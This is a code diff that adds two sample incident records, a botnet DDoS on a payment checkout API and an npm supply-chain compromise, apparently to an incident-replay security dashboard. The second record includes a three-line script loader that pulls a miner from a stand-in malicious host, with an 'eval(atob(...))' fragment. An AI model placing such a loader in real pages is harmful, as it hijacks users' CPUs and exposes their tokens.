@@ -184,6 +184,146 @@ export const incidentScenarios: IncidentReplayData[] = [
         }
       }
     ]
+  },
+  {
+    id: "INC-2024-102",
+    type: "DDoS / Resource Exhaustion",
+    service: "payment-gateway",
+    severity: "High",
+    time_detected: "2024-06-01 04:20:11 UTC",
+    description: "Sudden spike in traffic targeting the checkout API, causing 503 errors and high latency.",
+    ai_analysis: "Traffic analysis reveals a coordinated botnet attack targeting `/api/checkout`. The request pattern bypassed standard rate limiting by rotating IP addresses across 4,000+ distinct subnets. The payload size was manipulated to exhaust memory buffers in the payment processing service.",
+    timeline: [
+      {
+        id: "node-1",
+        label: "Traffic Spike",
+        type: "request",
+        status: "suspicious",
+        timestamp: "04:20:11.000",
+        details: [
+          { key: "RPS", value: "25,000" },
+          { key: "Source", value: "Global Botnet" }
+        ]
+      },
+      {
+        id: "node-2",
+        label: "Load Balancer",
+        type: "gateway",
+        status: "compromised",
+        timestamp: "04:20:11.500",
+        details: [
+          { key: "Status", value: "Degraded" },
+          { key: "Latency", value: "1200ms" }
+        ]
+      },
+      {
+        id: "node-3",
+        label: "Payment Service",
+        type: "service",
+        status: "compromised",
+        timestamp: "04:20:12.000",
+        details: [
+          { key: "Error Rate", value: "98%" },
+          { key: "Resource", value: "OOM Kill" }
+        ]
+      },
+      {
+        id: "node-4",
+        label: "Auto-Scaler",
+        type: "service",
+        status: "normal",
+        timestamp: "04:20:15.000",
+        details: [
+          { key: "Action", value: "Scale Up (+10 pods)" },
+          { key: "Result", value: "Insufficient" }
+        ]
+      },
+      {
+        id: "node-5",
+        label: "WAF Mitigation",
+        type: "gateway",
+        status: "normal",
+        timestamp: "04:20:45.000",
+        details: [
+          { key: "Action", value: "Geo-Block / Challenge" },
+          { key: "Effect", value: "Traffic Dropped" }
+        ]
+      }
+    ]
+  },
+  {
+    id: "INC-2024-115",
+    type: "Supply Chain Compromise",
+    service: "frontend-assets",
+    severity: "Critical",
+    time_detected: "2024-06-15 11:05:00 UTC",
+    description: "Malicious JavaScript detected serving crypto-mining warnings to end-users.",
+    ai_analysis: "A third-party dependency `react-ui-kit-v2` was compromised upstream (version 1.4.2). The malicious version injected a script loader pointing to `cdn-malware.xyz`. This script attempted to exfiltrate local storage tokens and utilize user CPU for mining operations.",
+    timeline: [
+      {
+        id: "node-1",
+        label: "Build Pipeline",
+        type: "code",
+        status: "compromised",
+        timestamp: "02:00:00.000",
+        details: [
+          { key: "Action", value: "npm install" },
+          { key: "Package", value: "react-ui-kit-v2@1.4.2" }
+        ]
+      },
+      {
+        id: "node-2",
+        label: "Deployment",
+        type: "service",
+        status: "normal",
+        timestamp: "02:15:00.000",
+        details: [
+          { key: "Environment", value: "Production" },
+          { key: "Deploy ID", value: "dep-8921" }
+        ]
+      },
+      {
+        id: "node-3",
+        label: "User Reports",
+        type: "request",
+        status: "suspicious",
+        timestamp: "11:00:00.000",
+        details: [
+          { key: "Source", value: "CSP Violation Reports" },
+          { key: "Domain", value: "cdn-malware.xyz" }
+        ]
+      },
+      {
+        id: "node-4",
+        label: "Threat Intel",
+        type: "gateway",
+        status: "suspicious",
+        timestamp: "11:05:00.000",
+        details: [
+          { key: "Signature", value: "Known Malware Domain" },
+          { key: "Confidence", value: "100%" }
+        ]
+      },
+      {
+        id: "node-5",
+        label: "Code Analysis",
+        type: "code",
+        status: "compromised",
+        timestamp: "11:10:00.000",
+        details: [
+          { key: "File", value: "node_modules/.../index.js" },
+          { key: "Snippet", value: "eval(atob('...'))" }
+        ],
+        codeContext: {
+          file: "node_modules/react-ui-kit-v2/dist/index.js",
+          function: "init()",
+          line: 1,
+          snippet: `1: (function(){var s=document.createElement('script');
+2: s.src='https://cdn-malware.xyz/miner.js';
+3: document.head.appendChild(s);})();`
+        }
+      }
+    ]
   }
 ];
 
